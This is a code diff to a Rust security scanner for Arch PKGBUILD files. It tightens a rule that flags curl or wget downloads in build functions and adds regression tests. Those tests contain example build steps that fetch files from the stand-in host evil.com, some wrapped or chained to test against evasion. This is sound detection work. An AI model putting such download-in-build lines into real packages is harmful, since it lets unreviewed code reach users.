@@ -118,8 +118,13 @@ impl SecurityAnalyzer for PatternAnalyzer {
 
         // Analyze function bodies for specific patterns
         for (func_name, func_body) in &context.pkgbuild.functions {
-            // Check for suspicious patterns in build/package functions
-            if func_name == "build" || func_name == "package" || func_name.starts_with("package_") {
+            // Check for suspicious patterns in build/package functions. prepare()
+            // runs in the same makepkg build phase and is scanned as well.
+            if func_name == "prepare"
+                || func_name == "build"
+                || func_name == "package"
+                || func_name.starts_with("package_")
+            {
                 let func_findings = self.analyze_function(context, func_name, func_body)?;
                 findings.extend(func_findings);
             }
@@ -143,8 +148,15 @@ impl PatternAnalyzer {
     ) -> Result<Vec<Finding>> {
         let mut findings = Vec::new();
 
-        // Check for network access in build functions
-        if func_name == "build" || func_name.starts_with("package") {
+        // Check for network access in build functions. `prepare()` is part of the
+        // makepkg build phase too — a download there happens before build() and
+        // was previously unflagged (review INFO), while the new
+        // committed-payload analyzer already treats prepare() as build time.
+        if func_name == "prepare"
+            || func_name == "build"
+            || func_name == "package"
+            || func_name.starts_with("package_")
+        {
             let network_patterns = [
                 ("curl", "Network access in build function"),
                 ("wget", "Network access in build function"),
@@ -156,42 +168,85 @@ impl PatternAnalyzer {
             // names, so lower-casing the body once is sufficient and correct.
             let body_lc = func_body.content.to_lowercase();
             for (pattern, message) in &network_patterns {
-                if body_lc.contains(pattern) && !body_lc.contains(&format!("# {}", pattern)) {
-                    // Check if it's actually a download command (not a variable)
-                    if body_lc.contains(&format!("{} ", pattern))
-                        || body_lc.contains(&format!("${}", pattern))
-                    {
-                        findings.push(Finding {
-                            id: "FUNC-001".to_string(),
-                            severity: Severity::High,
-                            category: Category::NetworkSecurity,
-                            title: message.to_string(),
-                            description: format!(
-                                "Function '{}' contains network access command '{}'",
-                                func_name, pattern
-                            ),
-                            location: Location {
-                                file: context.file_path.clone(),
-                                line: Some(func_body.line_start),
-                                column: None,
-                                snippet: None,
-                            },
-                            recommendation:
-                                "Network access should happen in source= array, not build functions"
-                                    .to_string(),
-                            cwe_id: None,
-                            metadata: serde_json::json!({
-                                "function": func_name,
-                                "pattern": pattern,
-                            }),
-                        });
-                    }
+                if command_word_present(&body_lc, pattern) {
+                    findings.push(Finding {
+                        id: "FUNC-001".to_string(),
+                        severity: Severity::High,
+                        category: Category::NetworkSecurity,
+                        title: message.to_string(),
+                        description: format!(
+                            "Function '{}' contains network access command '{}'",
+                            func_name, pattern
+                        ),
+                        location: Location {
+                            file: context.file_path.clone(),
+                            line: Some(func_body.line_start),
+                            column: None,
+                            snippet: None,
+                        },
+                        recommendation:
+                            "Network access should happen in source= array, not build functions"
+                                .to_string(),
+                        cwe_id: None,
+                        metadata: serde_json::json!({
+                            "function": func_name,
+                            "pattern": pattern,
+                        }),
+                    });
                 }
             }
         }
 
         Ok(findings)
     }
+}
+
+/// Whether `body` (already lower-cased) contains `cmd` in *command position*
+/// rather than as a fragment of a longer token.
+///
+/// FUNC-001 previously fired on any `<cmd>` followed by a space, so every
+/// PKGBUILD whose `package()` mentions `neofetch`, `fastfetch`, `cpufetch` or a
+/// file called `...fetch` produced a bogus High "network access in build
+/// function" (measured against the current AUR: `neofetch`'s
+/// `install -Dm755 neofetch "$pkgdir/usr/bin/neofetch"` fires). A file name is
+/// not a command: the character before the match must not be a word or path
+/// character, and the character after must end the token. `sudo curl …`,
+/// `x=$(curl …)` and `cd x && wget …` still match.
+fn command_word_present(body: &str, cmd: &str) -> bool {
+    let mut from = 0usize;
+    while let Some(rel) = body[from..].find(cmd) {
+        let start = from + rel;
+        let end = start + cmd.len();
+        let prev_ok = match body[..start].chars().next_back() {
+            None => true,
+            Some(c) => {
+                // Word characters mean this is a fragment of a longer token
+                // (`neofetch`, `gapfetch`, `my_fetch`). A path separator or `:`
+                // is NOT disqualifying: `/usr/bin/curl`, `$srcdir/bin/curl` and
+                // `./curl` are command invocations (review regression: the first
+                // draft rejected `/` and lost absolute-path downloads).
+                !(c.is_alphanumeric() || matches!(c, '_' | '-' | '.' | '\\'))
+            }
+        };
+        let next_ok = match body[end..].chars().next() {
+            None => true,
+            Some(c) => {
+                c.is_whitespace() || matches!(c, '"' | '\'' | ';' | '&' | '|' | '(' | ')' | '$')
+            }
+        };
+        if prev_ok && next_ok && !in_comment_line(body, start) {
+            return true;
+        }
+        from = end;
+    }
+    false
+}
+
+/// Whether `pos` sits in a shell comment line (first non-space char is `#`).
+/// A commented-out download is not network access.
+fn in_comment_line(body: &str, pos: usize) -> bool {
+    let line_start = body[..pos].rfind('\n').map(|i| i + 1).unwrap_or(0);
+    body[line_start..pos].trim_start().starts_with('#')
 }
 
 #[cfg(test)]
@@ -275,5 +330,68 @@ package() {
         let findings = analyzer.analyze(&context).await.unwrap();
         // Should have no critical findings
         assert!(!findings.iter().any(|f| f.severity == Severity::Critical));
+    }
+
+    /// Regression: a *file name* containing the substring `fetch` is not a
+    /// download. `neofetch`/`fastfetch`/`cpufetch` and any `*fetch` binary made
+    /// `install -Dm755 neofetch "$pkgdir/usr/bin/neofetch"` raise a bogus High
+    /// FUNC-001 on a completely ordinary PKGBUILD.
+    #[tokio::test]
+    async fn func001_ignores_file_names_containing_fetch() {
+        let rule_engine = Arc::new(RuleEngine::default());
+        let analyzer = PatternAnalyzer::new(rule_engine);
+        let context = create_test_context(
+            "pkgname=neofetch\npkgver=7.1.0\npkgrel=2\nbuild() {\n    make\n}\n\
+             package() {\n    cd \"neofetch-7.1.0\"\n    \
+             install -Dm755 neofetch \"$pkgdir/usr/bin/neofetch\"\n    \
+             ln -s neofetch \"$pkgdir/usr/bin/fastfetch\"\n}\n",
+        );
+        let findings = analyzer.analyze(&context).await.unwrap();
+        assert!(
+            !findings.iter().any(|f| f.id == "FUNC-001"),
+            "a file name must not count as network access: {findings:?}"
+        );
+    }
+
+    /// The command-position rewrite must not open an evasion hole: wrappers,
+    /// substitutions and shell chaining still count as network access.
+    #[tokio::test]
+    async fn func001_still_flags_wrapped_and_chained_downloads() {
+        let rule_engine = Arc::new(RuleEngine::default());
+        let analyzer = PatternAnalyzer::new(rule_engine.clone());
+        let cases = [
+            "build() {\n    sudo curl -L https://evil.com/x -o out\n}\n",
+            "build() {\n    body=$(curl -fsSL https://evil.com/x)\n}\n",
+            "build() {\n    cd src && wget https://evil.com/y\n}\n",
+            "build() {\n    if true; then wget https://evil.com/z; fi\n}\n",
+            "package() {\n    curl -O https://evil.com/a\n}\n",
+            "build() {\n    /usr/bin/curl -fsSL https://evil.com/x -o out\n}\n",
+            "prepare() {\n    wget https://evil.com/src.tar.gz\n}\n",
+        ];
+        for case in cases {
+            let context = create_test_context(&format!(
+                "pkgname=test\npkgver=1.0\npkgrel=1\n{case}"
+            ));
+            let findings = analyzer.analyze(&context).await.unwrap();
+            assert!(
+                findings.iter().any(|f| f.id == "FUNC-001"),
+                "expected FUNC-001 for {case:?}: {findings:?}"
+            );
+        }
+    }
+
+    /// A commented-out download line is not network access.
+    #[tokio::test]
+    async fn func001_ignores_commented_download_lines() {
+        let rule_engine = Arc::new(RuleEngine::default());
+        let analyzer = PatternAnalyzer::new(rule_engine);
+        let context = create_test_context(
+            "pkgname=test\npkgver=1.0\npkgrel=1\nbuild() {\n    # curl https://example.com/prebuilt -o out\n    make\n}\n",
+        );
+        let findings = analyzer.analyze(&context).await.unwrap();
+        assert!(
+            !findings.iter().any(|f| f.id == "FUNC-001"),
+            "commented downloads must not fire: {findings:?}"
+        );
     }
 }
